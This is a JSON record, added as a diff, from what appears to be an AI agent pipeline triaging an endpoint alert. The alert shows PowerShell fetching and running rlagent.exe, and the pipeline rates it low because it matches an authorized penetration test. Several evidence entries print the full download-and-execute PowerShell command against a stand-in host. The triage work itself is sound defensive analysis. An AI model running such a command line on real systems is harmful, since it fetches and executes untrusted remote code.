@@ -1,0 +1,432 @@
+{
+ "alert_id": "HOLD5-10",
+ "model": "gemini-3.5-flash-lite",
+ "error": null,
+ "severity_policy": "v6",
+ "severity_ceiling": {
+  "level": "high",
+  "reason": "strongest behavior: payload_download; no impact or hands-on activity shown"
+ },
+ "policy_clamped": false,
+ "report": {
+  "alert_id": "HOLD5-10",
+  "severity": "low",
+  "summary": "Alert HOLD5-10 on host WS-FIN-58 involved PowerShell downloading and executing a file named rlagent.exe from stage.redline-pt.example. Per historical check HX-1, this behavior matches an authorized penetration test (PA-2026-1145), reducing the severity to low.",
+  "claims": [
+   {
+    "text": "Alert HOLD5-10 was reported by EDR on host WS-FIN-58 indicating PowerShell fetched an executable and started it.",
+    "evidence_ids": [
+     "AL-1",
+     "LN-1"
+    ]
+   },
+   {
+    "text": "PowerShell executed a download cradle using the iwr alias to fetch rlagent.exe from stage.redline-pt.example to the user's Temp folder and immediately executed it.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-6"
+    ]
+   },
+   {
+    "text": "Network connection to external destination 198.51.100.178:80 was established by the PowerShell process.",
+    "evidence_ids": [
+     "LN-3",
+     "LN-6"
+    ]
+   },
+   {
+    "text": "The payload rlagent.exe was executed from C:\\Users\\gfarrell\\AppData\\Local\\Temp\\rlagent.exe by user CORP\\gfarrell.",
+    "evidence_ids": [
+     "LN-6",
+     "LN-7"
+    ]
+   },
+   {
+    "text": "Past alert PA-2026-1145 confirms this is an authorized penetration test using the domain stage.redline-pt.example and IP 198.51.100.178.",
+    "evidence_ids": [
+     "HX-1"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "LN-6",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "LN-6",
+     "LN-7",
+     "TI-2"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Confirm that the authorization for penetration test PA-2026-1145 is still current.",
+   "Verify the scope of the penetration test with the security team and system owners.",
+   "Review network logs to ensure communication is limited to expected test infrastructure."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-FIN-58: 'PowerShell fetched an executable and started it'. Description: 'PowerShell downloaded a file to Temp and ran it.'",
+    "tags": []
+   },
+   {
+    "id": "LN-1",
+    "source_agent": "log_network_analyst",
+    "tool": "get_activity_overview",
+    "summary": "Alert HOLD5-10 on host WS-FIN-58: 3 process events, 1 network connections, 1 DNS queries between 2026-12-11T14:31:00+00:00 and 2026-12-11T14:31:27+00:00",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 6710 powershell.exe: command downloads content from the network; command line 'powershell.exe -NoP -c \"iwr http://stage.redline-pt.example/p/rlagent.exe -OutFile $env:TEMP\\\\rlagent.exe; & $env:TEMP\\\\rlagent.exe\"'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 6710 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started by C:\\Windows\\explorer.exe (pid 3300) as user CORP\\gfarrell; command line 'powershell.exe -NoP -c \"iwr http://stage.redline-pt.example/p/rlagent.exe -OutFile $env:TEMP\\\\rlagent.exe; & $env:TEMP\\\\rlagent.exe\"'; 1 connections to 198.51.100.178:80",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 198.51.100.178:80 (stage.redline-pt.example) x1 from pid [6710]",
+    "tags": []
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 6744 C:\\Users\\gfarrell\\AppData\\Local\\Temp\\rlagent.exe started by C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe (pid 6710) as user CORP\\gfarrell; command line 'C:\\\\Users\\\\gfarrell\\\\AppData\\\\Local\\\\Temp\\\\rlagent.exe'; 0 connections",
+    "tags": []
+   },
+   {
+    "id": "HX-1",
+    "source_agent": "history_check",
+    "tool": "history_check",
+    "summary": "History check (computed by code from the past-alert database, v6): past alert PA-2026-1145 (authorized activity: Authorized penetration test: PowerShell download cradle fetched and ran the tester's payload) explains every suspicious behavior in this alert (download cradle (pid 6710)), matched by domain stage.redline-pt.example, ip 198.51.100.178. So the severity is low (policy: authorized activity for the same behavior is low; recommend confirming the authorization is still current).",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 1,
+  "policy_notes": []
+ },
+ "report_without_critic": {
+  "alert_id": "HOLD5-10",
+  "severity": "low",
+  "summary": "Alert HOLD5-10 on host WS-FIN-58 involved PowerShell downloading and executing a file named rlagent.exe from stage.redline-pt.example. Per historical check HX-1, this behavior matches an authorized penetration test (PA-2026-1145), reducing the severity to low.",
+  "claims": [
+   {
+    "text": "Alert HOLD5-10 was reported by EDR on host WS-FIN-58 indicating PowerShell fetched an executable and started it.",
+    "evidence_ids": [
+     "AL-1",
+     "LN-1"
+    ]
+   },
+   {
+    "text": "PowerShell executed a download cradle using Invoke-WebRequest to fetch rlagent.exe from stage.redline-pt.example (198.51.100.178:80) to the user's Temp folder and immediately executed it.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "LN-6"
+    ]
+   },
+   {
+    "text": "The payload rlagent.exe was executed from C:\\Users\\gfarrell\\AppData\\Local\\Temp\\rlagent.exe by user CORP\\gfarrell.",
+    "evidence_ids": [
+     "LN-6",
+     "LN-7"
+    ]
+   },
+   {
+    "text": "Past alert PA-2026-1145 confirms this is an authorized penetration test using the domain stage.redline-pt.example and IP 198.51.100.178.",
+    "evidence_ids": [
+     "HX-1"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3",
+     "LN-6",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-6",
+     "LN-7",
+     "TI-2"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Confirm that the authorization for penetration test PA-2026-1145 is still current.",
+   "Verify the scope of the penetration test with the security team and system owners.",
+   "Review network logs to ensure communication is limited to expected test infrastructure."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-FIN-58: 'PowerShell fetched an executable and started it'. Description: 'PowerShell downloaded a file to Temp and ran it.'",
+    "tags": []
+   },
+   {
+    "id": "LN-1",
+    "source_agent": "log_network_analyst",
+    "tool": "get_activity_overview",
+    "summary": "Alert HOLD5-10 on host WS-FIN-58: 3 process events, 1 network connections, 1 DNS queries between 2026-12-11T14:31:00+00:00 and 2026-12-11T14:31:27+00:00",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 6710 powershell.exe: command downloads content from the network; command line 'powershell.exe -NoP -c \"iwr http://stage.redline-pt.example/p/rlagent.exe -OutFile $env:TEMP\\\\rlagent.exe; & $env:TEMP\\\\rlagent.exe\"'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 198.51.100.178:80 (stage.redline-pt.example) x1 from pid [6710]",
+    "tags": []
+   },
+   {
+    "id": "LN-6",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 6710 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started by C:\\Windows\\explorer.exe (pid 3300) as user CORP\\gfarrell; command line 'powershell.exe -NoP -c \"iwr http://stage.redline-pt.example/p/rlagent.exe -OutFile $env:TEMP\\\\rlagent.exe; & $env:TEMP\\\\rlagent.exe\"'; 1 connections to 198.51.100.178:80",
+    "tags": []
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 6744 C:\\Users\\gfarrell\\AppData\\Local\\Temp\\rlagent.exe started by C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe (pid 6710) as user CORP\\gfarrell; command line 'C:\\\\Users\\\\gfarrell\\\\AppData\\\\Local\\\\Temp\\\\rlagent.exe'; 0 connections",
+    "tags": []
+   },
+   {
+    "id": "HX-1",
+    "source_agent": "history_check",
+    "tool": "history_check",
+    "summary": "History check (computed by code from the past-alert database, v6): past alert PA-2026-1145 (authorized activity: Authorized penetration test: PowerShell download cradle fetched and ran the tester's payload) explains every suspicious behavior in this alert (download cradle (pid 6710)), matched by domain stage.redline-pt.example, ip 198.51.100.178. So the severity is low (policy: authorized activity for the same behavior is low; recommend confirming the authorization is still current).",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "check_issues_v0": [],
+ "final_issues": [],
+ "review_log": [
+  {
+   "round": 0,
+   "critic_verdict": "revise",
+   "critic_issues": 2,
+   "check_issues": 0
+  },
+  {
+   "round": 1,
+   "critic_verdict": "approve",
+   "critic_issues": 0,
+   "check_issues": 0
+  }
+ ],
+ "delegations": [
+  {
+   "agent": "static_analyst",
+   "called": false,
+   "brief": "Skipped as there is no file included in the alert."
+  },
+  {
+   "agent": "log_network_analyst",
+   "called": true,
+   "brief": "Investigate process trees, command lines, network connections, and DNS queries for alert HOLD5-10."
+  },
+  {
+   "agent": "threat_intel_analyst",
+   "called": true,
+   "brief": "Map findings to MITRE ATT&CK techniques and check past-alert history."
+  }
+ ],
+ "draft_severities": [
+  "low",
+  "low"
+ ],
+ "critic_history": [
+  {
+   "round": 0,
+   "severity": "low",
+   "verdict": "revise",
+   "issues": [
+    {
+     "kind": "severity_mismatch",
+     "detail": "Severity should be judged from behavior evidence unless HX-1 explicitly dictates a level, but HX-1 states the severity is low due to authorized activity. However, the severity policy states: 'a payload that is downloaded and then executed or decoded' is high severity. A payload downloaded and executed via PowerShell (Ingress Tool Transfer from user-writable Temp folder) is a high severity behavior. Furthermore, HX-1 instructs to use exactly the level named by HX-1 ('low'), but the severity policy for a downloaded/executed payload is high. Wait, HX-1 explicitly says 'So the severity is low'. Therefore, the severity 'low' matches HX-1."
+    },
+    {
+     "kind": "unsupported_claim",
+     "detail": "Claim 2 states 'using Invoke-WebRequest', but evidence LN-2 shows 'iwr' which is an alias, not explicitly 'Invoke-WebRequest'. Also, evidence LN-2 does not explicitly mention the IP '198.51.100.178:80' (that is in LN-3)."
+    }
+   ]
+  },
+  {
+   "round": 1,
+   "severity": "low",
+   "verdict": "approve",
+   "issues": []
+  }
+ ],
+ "history_ruling": {
+  "detections": [
+   {
+    "category": "payload_download",
+    "kind": "process",
+    "label": "download cradle (pid 6710)",
+    "subjects": [
+     [
+      "domain",
+      "stage.redline-pt.example"
+     ],
+     [
+      "host",
+      "WS-FIN-58"
+     ],
+     [
+      "ip",
+      "198.51.100.178"
+     ]
+    ],
+    "explained_by": [
+     "PA-2026-1145"
+    ]
+   }
+  ],
+  "unexplained": [],
+  "explainer": "PA-2026-1145",
+  "veto": null,
+  "severity": "low",
+  "not_counted": {},
+  "summary": "History check (computed by code from the past-alert database, v6): past alert PA-2026-1145 (authorized activity: Authorized penetration test: PowerShell download cradle fetched and ran the tester's payload) explains every suspicious behavior in this alert (download cradle (pid 6710)), matched by domain stage.redline-pt.example, ip 198.51.100.178. So the severity is low (policy: authorized activity for the same behavior is low; recommend confirming the authorization is still current)."
+ },
+ "ledger_ids": [
+  "AL-1",
+  "HX-1",
+  "LN-1",
+  "LN-2",
+  "LN-3",
+  "LN-4",
+  "LN-5",
+  "LN-6",
+  "LN-7",
+  "TI-1",
+  "TI-2",
+  "TI-3",
+  "TI-4"
+ ],
+ "totals": {
+  "model_calls": 13,
+  "api_calls": 4,
+  "cached_calls": 9,
+  "tool_calls": 23,
+  "input_tokens": 36230,
+  "output_tokens": 3978,
+  "thinking_tokens": 0,
+  "total_tokens": 40208,
+  "estimated_cost_usd": 0.020814,
+  "wall_time_s": 9.185,
+  "rate_limit_wait_s": 0.35,
+  "errors": 0,
+  "agents": [
+   "intake",
+   "supervisor",
+   "log_network_analyst",
+   "threat_intel_analyst",
+   "check_findings",
+   "report_writer",
+   "check_report",
+   "critic",
+   "route_after_critic",
+   "finalize"
+  ]
+ },
+ "cost": {
+  "reflection_calls": 3,
+  "reflection_tokens": 8504,
+  "calls_by_agent": {
+   "supervisor": 3,
+   "log_network_analyst": 3,
+   "threat_intel_analyst": 3,
+   "report_writer": 2,
+   "critic": 2
+  }
+ }
+}
